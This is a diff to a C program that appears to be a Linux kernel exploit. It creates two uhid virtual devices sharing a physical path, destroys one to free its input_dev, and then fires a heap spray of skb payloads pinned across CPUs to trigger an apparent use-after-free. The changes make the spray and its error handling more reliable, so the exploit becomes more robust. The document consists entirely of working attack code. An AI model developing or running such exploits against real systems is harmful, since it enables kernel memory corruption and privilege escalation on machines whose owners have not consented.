@@ -271,6 +271,10 @@ static int spray_setup(int cpu, unsigned char **buf) {
 
 	for (int p = 0; p < SPRAY_PAIRS; p++)
 		spray_fd[p][0] = spray_fd[p][1] = -1;
+	if (cpu < -1 || cpu >= CPU_SETSIZE) {
+		fprintf(stderr, "invalid cpu %d\n", cpu);
+		return -1;
+	}
 	if (cpu >= 0) {
 		CPU_ZERO(&set);
 		CPU_SET(cpu, &set);
@@ -309,40 +313,46 @@ static int spray_setup(int cpu, unsigned char **buf) {
  * shared sweep. */
 static int spray_fire(int n, const unsigned char *buf, int payload_mode) {
 	cpu_set_t saved, one;
-	long per_cpu;
+	int avail = 0, idx = 0;
+	long per_cpu, extra;
 
 	build_payload((unsigned char *)buf, SPRAY_LEN, payload_mode);
 
+	if (n <= 0)
+		return 0;
 	if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
 		return -1;
-	if (n >= 8) {
-		per_cpu = n / 8;
-		for (int c = 0; c < 8; c++) {
-			if (!CPU_ISSET(c, &saved))
-				continue;
-			CPU_ZERO(&one);
-			CPU_SET(c, &one);
-			sched_setaffinity(0, sizeof(one), &one);
-			for (long i = 0; i < per_cpu; i++) {
-				int p = (int)(i % SPRAY_PAIRS);
-				if (write(spray_fd[p][0], buf, SPRAY_LEN) !=
-				    (ssize_t)SPRAY_LEN) {
-					perror("spray write");
-					return -1;
-				}
-			}
+	for (int c = 0; c < CPU_SETSIZE; c++)
+		if (CPU_ISSET(c, &saved))
+			avail++;
+	if (avail <= 0)
+		return -1;
+	per_cpu = n / avail;
+	extra = n % avail;
+	for (int c = 0; c < CPU_SETSIZE; c++) {
+		long count;
+
+		if (!CPU_ISSET(c, &saved))
+			continue;
+		count = per_cpu + (idx++ < extra ? 1 : 0);
+		CPU_ZERO(&one);
+		CPU_SET(c, &one);
+		if (sched_setaffinity(0, sizeof(one), &one) < 0) {
+			perror("sched_setaffinity");
+			sched_setaffinity(0, sizeof(saved), &saved);
+			return -1;
 		}
-		sched_setaffinity(0, sizeof(saved), &saved);
-	} else {
-		for (long i = 0; i < n; i++) {
-			int p = (int)(i % SPRAY_PAIRS);
-			if (write(spray_fd[p][0], buf, SPRAY_LEN) !=
+		for (long i = 0; i < count; i++) {
+			int sp = (int)(i % SPRAY_PAIRS);
+			if (write(spray_fd[sp][0], buf, SPRAY_LEN) !=
 			    (ssize_t)SPRAY_LEN) {
 				perror("spray write");
+				sched_setaffinity(0, sizeof(saved), &saved);
 				return -1;
 			}
 		}
 	}
+	sched_setaffinity(0, sizeof(saved), &saved);
 	return 0;
 }
 
@@ -406,7 +416,15 @@ int main(int argc, char **argv) {
 		} else if (!strcmp(argv[i], "--payload") && i + 1 < argc) {
 			payload_mode = atoi(argv[++i]);
 		} else if (!strcmp(argv[i], "--cpu") && i + 1 < argc) {
-			cpu = atoi(argv[++i]);
+			char *end = NULL;
+			long v;
+			errno = 0;
+			v = strtol(argv[++i], &end, 10);
+			if (errno || !end || *end || v < -1 || v >= CPU_SETSIZE) {
+				fprintf(stderr, "invalid --cpu value\n");
+				return 2;
+			}
+			cpu = (int)v;
 		} else if (!strcmp(argv[i], "--spread") && i + 2 < argc) {
 			spray_n = atol(argv[++i]);
 			spread_ms = atol(argv[++i]);
@@ -423,47 +441,63 @@ int main(int argc, char **argv) {
 	if (spray_n > 0 && spray_setup(cpu, &spray_buf) < 0)
 		return 1;
 
-	int fd_t = uhid_open();
-	if (fd_t < 0)
-		return 1;
-	int fd_p = uhid_open();
-	if (fd_p < 0)
-		return 1;
-
+	int rc = 1;
+	int fd_t = -1, fd_p = -1;
+	int touch_created = 0, pad_created = 0;
 	long t0 = now_ms();
+	fd_t = uhid_open();
+	if (fd_t < 0)
+		goto out;
+	fd_p = uhid_open();
+	if (fd_p < 0)
+		goto out;
 	if (uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101,
 			rdesc_touch, sizeof(rdesc_touch)) < 0)
-		return 1;
+		goto out;
+	touch_created = 1;
 	if (uhid_create(fd_p, NAME_PAD, PHYS_COMMON, 0x1102,
 			rdesc_pad, sizeof(rdesc_pad)) < 0)
-		return 1;
+		goto out;
+	pad_created = 1;
 	printf("[*] created touch(pid=0x1101) + pad(pid=0x1102), same phys\n");
 
 	if (!probe_only) {
-		pump_until_start(fd_t, t0 + 1000);
-		pump_until_start(fd_p, t0 + 1000);
+		int p1 = pump_until_start(fd_t, t0 + 1000);
+		int p2 = pump_until_start(fd_p, t0 + 1000);
+		if (p1 < 0 || p2 < 0) {
+			fprintf(stderr, "[-] probe pump failed\n");
+			goto out;
+		}
+		if (!p1 || !p2)
+			fprintf(stderr, "[!] probe START not seen before timeout\n");
 		printf("[*] both devices probed\n");
 	}
 
 	if (destroy_only || probe_only) {
 		printf("[*] probe/destroy-only mode: nothing triggered\n");
-		uhid_destroy(fd_t);
-		uhid_destroy(fd_p);
-		return 0;
+		rc = 0;
+		goto out;
 	}
 
 	printf("[*] destroying touch side (frees its input_dev)\n");
 	uhid_destroy(fd_t);
+	touch_created = 0;
 	if (spray_n > 0) {
 		if (spread_ms > 0) {
 			printf("[*] spreading %ld skbs over %ldms (payload=%d)\n",
 				spray_n, spread_ms, payload_mode);
-			spray_spread(spray_n, spread_ms, spray_buf,
-				     payload_mode);
+			if (spray_spread(spray_n, spread_ms, spray_buf,
+					 payload_mode) < 0) {
+				fprintf(stderr, "[-] spray failed\n");
+				goto out;
+			}
 		} else {
 			printf("[*] spraying %ld x %luB skbs (payload=%d)\n",
 				spray_n, SPRAY_LEN, payload_mode);
-			spray_fire(spray_n, spray_buf, payload_mode);
+			if (spray_fire(spray_n, spray_buf, payload_mode) < 0) {
+				fprintf(stderr, "[-] spray failed\n");
+				goto out;
+			}
 		}
 	}
 	if (spread_ms <= 0)
@@ -481,10 +515,23 @@ int main(int argc, char **argv) {
 		printf("[!] input write failed: %s\n", strerror(errno));
 
 	long dl = now_ms() + 300;
-	pump_until_start(fd_p, dl); /* drain events briefly */
+	int pr = pump_until_start(fd_p, dl); /* drain events briefly */
+	if (pr < 0)
+		fprintf(stderr, "[!] final pump failed\n");
 
 	uhid_destroy(fd_p);
-	spray_release();
+	pad_created = 0;
 	printf("[+] sequence complete\n");
-	return 0;
+	rc = 0;
+out:
+	if (pad_created)
+		uhid_destroy(fd_p);
+	if (touch_created)
+		uhid_destroy(fd_t);
+	if (fd_p >= 0)
+		close(fd_p);
+	if (fd_t >= 0)
+		close(fd_t);
+	spray_release();
+	return rc;
 }
